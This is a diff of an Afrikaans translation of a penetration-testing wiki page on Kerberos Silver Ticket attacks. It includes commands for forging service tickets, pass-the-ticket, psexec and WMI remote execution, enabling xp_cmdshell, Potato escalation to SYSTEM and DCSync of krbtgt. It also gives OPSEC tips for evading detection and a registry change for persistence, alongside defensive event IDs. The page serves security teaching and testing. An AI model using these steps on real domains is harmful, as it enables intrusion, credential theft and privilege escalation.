@@ -1,27 +1,27 @@
-# Silver Ticket
+# <span class="translation-source-anchor" id="silver-ticket"></span>Silwerkaartjie
 
 {{#include ../../banners/hacktricks-training.md}}
 
 
 
-## Silver ticket
+## <span class="translation-source-anchor" id="silver-ticket-1"></span>Silwerkaartjie
 
-Die **Silver Ticket**-aanval behels die uitbuiting van dienst kaartjies in Active Directory (AD)-omgewings. Hierdie metode maak staat op die **verkryging van die NTLM-hash van ’n diensrekening**, soos ’n rekenaarrekening, om ’n Ticket Granting Service (TGS)-kaartjie te vervals. Met hierdie vervalste kaartjie kan ’n aanvaller toegang tot spesifieke dienste op die netwerk verkry en **enige gebruiker naboots**, gewoonlik met die doel om administrateurvoorregte te verkry. Daar word beklemtoon dat die gebruik van AES-sleutels om kaartjies te vervals veiliger is en minder maklik opgespoor word.<sup>[[1]](#references)[[2]](#references)</sup>
+Die **Silwerkaartjie** -aanval behels die uitbuiting van dienstkaartjies in Active Directory (AD)-omgewings. Hierdie metode berus op die **verkryging van die NTLM-hash van ’n diensrekening**, soos ’n rekenaarrekening, om ’n Ticket Granting Service (TGS)-kaartjie te vervals. Met hierdie vervalste kaartjie kan ’n aanvaller toegang tot spesifieke dienste op die netwerk verkry en **enige gebruiker naboots**, gewoonlik met die doel om administratiewe voorregte te verkry. Daar word beklemtoon dat die gebruik van AES-sleutels om kaartjies te vervals veiliger en moeiliker opspoorbaar is.<sup>[[1]](#references)[[2]](#references)</sup>
 
 > [!WARNING]
-> Silver Tickets is moeiliker om op te spoor as Golden Tickets omdat hulle slegs die **hash van die diensrekening** vereis, nie die krbtgt-rekening nie. Hulle is egter beperk tot die spesifieke diens waarop hulle gemik is. Boonop, deur bloot ’n gebruiker se wagwoord te steel.
-Boonop, as jy die wagwoord van ’n **rekening met ’n SPN** in die hande kry, kan jy daardie wagwoord gebruik om ’n Silver Ticket te skep wat enige gebruiker vir daardie diens naboots.
+> Silwerkaartjies is moeiliker opspoorbaar as Goue kaartjies omdat hulle slegs die **hash van die diensrekening** vereis, nie die krbtgt-rekening nie. Hulle is egter beperk tot die spesifieke diens wat geteiken word. Boonop, om bloot ’n gebruiker se wagwoord te steel.
+Verder, as jy die **wagwoord van ’n rekening met ’n SPN** kompromitteer, kan jy daardie wagwoord gebruik om ’n Silwerkaartjie te skep wat enige gebruiker by daardie diens naboots.
 
-### Moderne Kerberos-veranderinge (domeine wat slegs AES gebruik)
+### <span class="translation-source-anchor" id="modern-kerberos-changes-aes-only-domains"></span>Moderne Kerberos-veranderinge (domeine wat slegs AES gebruik)
 
-- Windows-opdaterings vanaf **8 Nov 2022 (KB5021131)** stel dienstkaartjies by verstek op AES-sessiesleutels wanneer moontlik, en faseer RC4 uit. Daar word verwag dat DC’s teen middel 2026 by verstek **RC4 gedeaktiveer** sal hê, dus misluk die gebruik van NTLM/RC4-hashes vir Silver Tickets al hoe meer met `KRB_AP_ERR_MODIFIED`. Onttrek altyd **AES-sleutels** (`aes256-cts-hmac-sha1-96` / `aes128-cts-hmac-sha1-96`) vir die teikendiensrekening.<sup>[[5]](#references)</sup>
-- As die diensrekening se `msDS-SupportedEncryptionTypes` tot AES beperk is, moet jy met `/aes256` of `-aesKey` vervals; RC4 (`/rc4` of `-nthash`) sal nie werk nie, selfs al het jy die NTLM-hash.<sup>[[6]](#references)</sup>
-- gMSA-/rekenaarrekeninge roteer elke 30 dae; dump die **huidige AES-sleutel** vanaf LSASS, Secretsdump/NTDS of DCsync voordat jy vervals.
-- OPSEC: die verstekkaartjieleeftyd in nutsgoed is dikwels **10 jaar**; stel realistiese tydsduur (bv. `-duration 600` minute) om opsporing weens abnormale leeftye te vermy.<sup>[[6]](#references)</sup>
+- Windows-opdaterings wat vanaf **8 November 2022 (KB5021131)** begin het, stel dienstkaartjies by verstek op **AES-sessiesleutels** wanneer dit moontlik is, en faseer RC4 uit. Daar word verwag dat RC4 op domeinbeheerders teen middel 2026 **by verstek gedeaktiveer sal wees**. Daarom misluk die gebruik van NTLM/RC4-hashes vir silwerkaartjies al hoe meer met `KRB_AP_ERR_MODIFIED`. Onttrek altyd **AES-sleutels** (`aes256-cts-hmac-sha1-96` / `aes128-cts-hmac-sha1-96`) vir die teikendiensrekening.<sup>[[5]](#references)</sup>
+- As `msDS-SupportedEncryptionTypes` vir die diensrekening tot AES beperk is, moet jy met `/aes256` of `-aesKey` vervals; RC4 (`/rc4` of `-nthash`) sal nie werk nie, selfs al het jy die NTLM-hash.<sup>[[6]](#references)</sup>
+- gMSA-/rekenaarrekeninge roteer elke 30 dae; stort die **huidige AES-sleutel** uit LSASS, Secretsdump/NTDS of DCsync voordat jy vervals.
+- OPSEC: die verstekleeftyd van kaartjies in nutsmiddels is dikwels **10 jaar**; stel realistiese tydsduur (bv. `-duration 600` minute) in om opsporing weens abnormale leeftye te vermy.<sup>[[6]](#references)</sup>
 
-Vir die skep van kaartjies word verskillende nutsgoed gebruik, afhangend van die bedryfstelsel:
+Vir die skep van kaartjies word verskillende nutsmiddels gebruik, afhangend van die bedryfstelsel:
 
-### Op Linux
+### <span class="translation-source-anchor" id="on-linux"></span>Op Linux
 
 ```bash
 # Forge with AES instead of RC4 (supports gMSA/machine accounts)
@@ -38,7 +38,7 @@ export KRB5CCNAME=/root/impacket-examples/<TICKET_NAME>.ccache
 python psexec.py <DOMAIN>/<USER>@<TARGET> -k -no-pass
 ```
 
-### Op Windows
+### <span class="translation-source-anchor" id="on-windows"></span>Op Windows
 
 ```bash
 # Using Rubeus to request a service ticket and inject (works when you already have a TGT)
@@ -61,11 +61,11 @@ mimikatz.exe "kerberos::ptt <TICKET_FILE>"
 .\PsExec.exe -accepteula \\<TARGET> cmd
 ```
 
-Die CIFS-diens word uitgelig as ’n algemene teiken om toegang tot die slagoffer se lêerstelsel te verkry, maar ander dienste soos HOST en RPCSS kan ook uitgebuit word vir take en WMI-navrae.
+Die CIFS-diens word as ’n algemene teiken uitgelig om toegang tot die slagoffer se lêerstelsel te verkry, maar ander dienste soos HOST en RPCSS kan ook vir take en WMI-navrae uitgebuit word.
 
-### Voorbeeld: MSSQL-diens (MSSQLSvc) + Potato na SYSTEM
+### <span class="translation-source-anchor" id="example-mssql-service-mssqlsvc--potato-to-system"></span>Voorbeeld: MSSQL-diens (MSSQLSvc) + Potato tot SYSTEM
 
-As jy die NTLM-hash (of AES-sleutel) het vir die rekening wat ’n **geregistreerde, presiese SQL-diens-SPN** besit, kan daardie diens ’n vervalste diensticket aanvaar. Die diensklas en gasheernaam in die ticket moet met die werklike SPN ooreenstem; moenie aanvaar dat elke installasie `MSSQLSvc/` gebruik nie. Die beweerde identiteit moet ook aan ’n SQL-aanmelding gekoppel wees met die nodige toestemmings om `xp_cmdshell` te aktiveer en uit te voer. Suksesvolle `xp_cmdshell`-opdragte loop onder die SQL-diensproses se identiteit (of ’n gekonfigureerde proxy vir bellers wat nie sysadmin is nie). Gaan daardie **proses-token** na vir geaktiveerde `SeImpersonatePrivilege` voordat jy ’n afsonderlike Potato-roete oorweeg; ’n dienskonfigurasie of SPN alleen bewys dit nie.<sup>[[4]](#references)</sup>
+As jy die NTLM-hash (of AES-sleutel) het vir die rekening wat ’n **geregistreerde, presiese SQL-diens-SPN** besit, kan daardie diens ’n vervalste dienstkaartjie aanvaar. Die diensklas en gasheernaam in die kaartjie moet met die werklike SPN ooreenstem; moenie aanvaar dat elke installasie `MSSQLSvc/` gebruik nie. Die opgegewe identiteit moet ook aan ’n SQL-aanmelding gekoppel wees met die nodige toestemmings om `xp_cmdshell` te aktiveer en uit te voer. Suksesvolle `xp_cmdshell`-opdragte loop onder die SQL-diensproses se identiteit (of ’n opgestelde instaanrekening vir oproepers wat nie sysadmin is nie). Inspekteer daardie **prosesbewysstuk** vir geaktiveerde `SeImpersonatePrivilege` voordat jy ’n aparte Potato-roete oorweeg; ’n dienskonfigurasie of SPN alleen bewys dit nie.<sup>[[4]](#references)</sup>
 
 ```bash
 # Forge a silver ticket for MSSQLSvc (AES example)
@@ -78,7 +78,7 @@ impacket-mssqlclient -k -no-pass <DOMAIN>/administrator@<host.fqdn>:1433 \
   -q "EXEC sp_configure 'show advanced options',1;RECONFIGURE;EXEC sp_configure 'xp_cmdshell',1;RECONFIGURE;EXEC xp_cmdshell 'whoami'"
 ```
 
-- As die resulterende konteks SeImpersonatePrivilege het (dikwels die geval vir diensrekeninge), gebruik ’n Potato-variant om SYSTEM te kry:
+- As die resulterende konteks SeImpersonatePrivilege het (dikwels die geval met diensrekeninge), gebruik ’n Potato-variant om SYSTEM te verkry:
 
 ```bash
 # On the target host (via xp_cmdshell or interactive), run e.g. PrintSpoofer/GodPotato
@@ -99,42 +99,42 @@ Oorsig van Potato-tegnieke:
 ../windows-local-privilege-escalation/roguepotato-and-printspoofer.md
 {{#endref}}
 
-## Beskikbare dienste
+## <span class="translation-source-anchor" id="available-services"></span>Beskikbare dienste
 
-| Dienssoort                               | Silver Tickets vir dienste                                                  |
-| ---------------------------------------- | -------------------------------------------------------------------------- |
-| WMI                                      | <p>HOST</p><p>RPCSS</p>                                                    |
-| PowerShell Remoting                      | <p>HOST</p><p>HTTP</p><p>Afhangend van die OS ook:</p><p>WSMAN</p><p>RPCSS</p> |
-| WinRM                                    | <p>HOST</p><p>HTTP</p><p>Soms kan jy net vra vir: WINRM</p> |
-| Geskeduleerde take                       | HOST                                                                       |
-| Windows-lêerdeling, ook psexec           | CIFS                                                                       |
-| LDAP-bewerkings, insluitend DCSync       | LDAP                                                                       |
-| Windows Remote Server Administration Tools | <p>RPCSS</p><p>LDAP</p><p>CIFS</p>                                         |
-| Golden Tickets                           | krbtgt                                                                     |
+| Dienssoort                               | Diens-Silver-Tickets                                                     |
+| ------------------------------------------ | -------------------------------------------------------------------------- |
+| WMI                                        | <p>GASHEER</p><p>RPCSS</p>                                                    |
+| PowerShell-afstandbestuur                        | <p>HOST</p><p>HTTP</p><p>Afhangend van die bedryfstelsel ook:</p><p>WSMAN</p><p>RPCSS</p> |
+| WinRM                                      | <p>HOST</p><p>HTTP</p><p>Soms kan jy net vra vir: WINRM</p> |
+| Geskeduleerde take                            | GASHEER                                                                       |
+| Windows-lêerdeling, ook psexec            | CIFS                                                                       |
+| LDAP-bewerkings, insluitend DCSync           | LDAP                                                                       |
+| Windows-nutsgoed vir afstandbedieneradministrasie | <p>RPCSS</p><p>LDAP</p><p>CIFS</p>                                         |
+| Goue kaartjies                             | krbtgt                                                                     |
 
-Met **Rubeus** kan jy al hierdie tickets aanvra met die parameter:
+Met **Rubeus** kan jy **al hierdie kaartjies aanvra** deur die parameter te gebruik:
 
 - `/altservice:host,RPCSS,http,wsman,cifs,ldap,krbtgt,winrm`
 
-### Silver Tickets-gebeurtenis-ID's
+### <span class="translation-source-anchor" id="silver-tickets-event-ids"></span>Silwerkaartjies-gebeurtenis-ID’s
 
-- 4624: Aantekening van rekening
-- 4634: Afmelding van rekening
-- 4672: Admin-aanmelding
-- **Geen voorafgaande 4768/4769 op die DC** vir dieselfde kliënt/diens is 'n algemene aanduiding dat 'n vervalste TGS direk aan die diens aangebied word.
-- 'n Buitengewoon lang ticket-leeftyd of onverwagte enkripsietipe (RC4 wanneer die domein AES afdwing) val ook op in 4769/4624-data.
+- 4624: Rekeningaanmelding
+- 4634: Rekening afgemeld
+- 4672: Administrateur-aanmelding
+- **Geen voorafgaande 4768/4769 op die DC** vir dieselfde kliënt/diens is ’n algemene aanduiding dat ’n vervalste TGS direk aan die diens voorgelê word.
+- ’n Abnormaal lang kaartjie-leeftyd of onverwagte enkripsietipe (RC4 wanneer die domein AES afdwing) staan ook uit in 4769/4624-data.
 
-## Volharding
+## <span class="translation-source-anchor" id="persistence"></span>Volharding
 
-Om te verhoed dat masjiene hul wagwoord elke 30 dae verander, stel `HKLM\SYSTEM\CurrentControlSet\Services\Netlogon\Parameters\DisablePasswordChange = 1` of stel `HKLM\SYSTEM\CurrentControlSet\Services\NetLogon\Parameters\MaximumPasswordAge` op 'n waarde groter as 30 dae om die rotasietydperk aan te dui waarteen die masjien se wagwoord verander moet word.<sup>[[3]](#references)</sup>
+Om te voorkom dat masjiene hul wagwoord elke 30 dae verander, stel `HKLM\SYSTEM\CurrentControlSet\Services\Netlogon\Parameters\DisablePasswordChange = 1` in, of jy kan `HKLM\SYSTEM\CurrentControlSet\Services\NetLogon\Parameters\MaximumPasswordAge` stel op ’n waarde groter as 30 dae om die rotasietydperk aan te dui waarna die masjien se wagwoord verander moet word.<sup>[[3]](#references)</sup>
 
-## Misbruik van Service tickets
+## <span class="translation-source-anchor" id="abusing-service-tickets"></span>Misbruik van dienskaartjies
 
-In die volgende voorbeelde, kom ons neem aan dat die ticket verkry is deur die administrateurrekening na te boots.
+In die volgende voorbeelde kan ons ons voorstel dat die kaartjie verkry is deur die administrateurrekening na te boots.
 
 ### CIFS
 
-Met hierdie ticket sal jy toegang tot die `C$`- en `ADMIN$`-vouers kan kry via **SMB** (indien hulle blootgestel is) en lêers na 'n deel van die afgeleë lêerstelsel kan kopieer deur iets soos die volgende te doen:
+Met hierdie kaartjie sal jy toegang tot die `C$`- en `ADMIN$`-vouers via **SMB** hê (indien hulle blootgestel is) en lêers na ’n deel van die afgeleë lêerstelsel kan kopieer deur iets soos die volgende te doen:
 
 ```bash
 dir \\vulnerable.computer\C$
@@ -142,14 +142,14 @@ dir \\vulnerable.computer\ADMIN$
 copy afile.txt \\vulnerable.computer\C$\Windows\Temp
 ```
 
-Jy sal ook ’n shell binne die host kan kry of arbitrêre opdragte kan uitvoer met **psexec**:
+Jy sal ook ’n dop binne die gasheer kan verkry of arbitrêre opdragte kan uitvoer met **psexec**:
 
 
 {{#ref}}
 ../lateral-movement/psexec-and-winexec.md
 {{#endref}}
 
-### HOST
+### <span class="translation-source-anchor" id="host"></span>GASHEER
 
 Met hierdie toestemming kan jy geskeduleerde take op afgeleë rekenaars skep en arbitrêre opdragte uitvoer:
 
@@ -165,9 +165,9 @@ schtasks /query /S some.vuln.pc
 schtasks /Run /S mcorp-dc.moneycorp.local /TN "SomeTaskName"
 ```
 
-### HOST + RPCSS
+### <span class="translation-source-anchor" id="host--rpcss"></span>GASHEER + RPCSS
 
-Met hierdie tickets kan jy **WMI op die slagofferstelsel uitvoer**:
+Met hierdie kaartjies kan jy **WMI op die slagofferstelsel uitvoer**:
 
 ```bash
 #Check you have enough privileges
@@ -186,15 +186,15 @@ Vind **meer inligting oor wmiexec** op die volgende bladsy:
 ../lateral-movement/wmiexec.md
 {{#endref}}
 
-### GASHEER + WSMAN (WINRM)
+### <span class="translation-source-anchor" id="host--wsman-winrm"></span>GASHEER + WSMAN (WINRM)
 
-Met WinRM-toegang tot ’n rekenaar kan jy **toegang daartoe verkry** en selfs ’n PowerShell kry:
+Met winrm-toegang tot ’n rekenaar kan jy **toegang daartoe kry** en selfs ’n PowerShell kry:
 
 ```bash
 New-PSSession -Name PSC -ComputerName the.computer.name; Enter-PSSession PSC
 ```
 
-Gaan die volgende bladsy na om **meer maniere te leer om met winrm aan ’n afgeleë gasheer te koppel**:
+Besoek die volgende bladsy om **meer maniere te leer om met winrm aan ’n afgeleë gasheer te koppel**:
 
 
 {{#ref}}
@@ -206,7 +206,7 @@ Gaan die volgende bladsy na om **meer maniere te leer om met winrm aan ’n afge
 
 ### LDAP
 
-Met hierdie voorreg kan jy die DC-databasis met **DCSync** dump:
+Met hierdie voorreg kan jy die DC-databasis met **DCSync** uitdump:
 
 ```
 mimikatz(commandline) # lsadump::dcsync /dc:pcdc.domain.local /domain:domain.local /user:krbtgt
@@ -222,11 +222,11 @@ dcsync.md
 
 ## <span class="translation-source-anchor" id="references"></span>Verwysings
 
-- [1] [Kerberos: Silver Tickets - ired.team](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/kerberos-silver-tickets)
+- [1] [Kerberos: Silwerkaartjies - ired.team](https://ired.team/offensive-security-experiments/active-directory-kerberos-abuse/kerberos-silver-tickets)
 - [2] [Kerberos (II): Hoe om Kerberos aan te val? - Tarlogic](https://www.tarlogic.com/blog/how-to-attack-kerberos/)
 - [3] [Masjienrekeningwagwoordproses - Microsoft Tech Community](https://techcommunity.microsoft.com/blog/askds/machine-account-password-process/396027)
-- [4] [HTB Sendai – 0xdf: Silver Ticket + Potato-pad](https://0xdf.gitlab.io/2025/08/28/htb-sendai.html)
+- [4] [HTB Sendai – 0xdf: Silwerkaartjie + Potato-pad](https://0xdf.gitlab.io/2025/08/28/htb-sendai.html)
 - [5] [KB5021131 Kerberos-verharding en RC4-veroudering](https://support.microsoft.com/en-us/topic/kb5021131-how-to-manage-the-kerberos-protocol-changes-related-to-cve-2022-37966-fd837ac3-cdec-4e76-a6ec-86e67501407d)
-- [6] [Impacket ticketer.py huidige opsies (AES/keytab/duur)](https://kb.offsec.nl/tools/framework/impacket/ticketer-py/)
+- [6] [Huidige opsies vir Impacket ticketer.py (AES/keytab/duur)](https://kb.offsec.nl/tools/framework/impacket/ticketer-py/)
 
 {{#include ../../banners/hacktricks-training.md}}
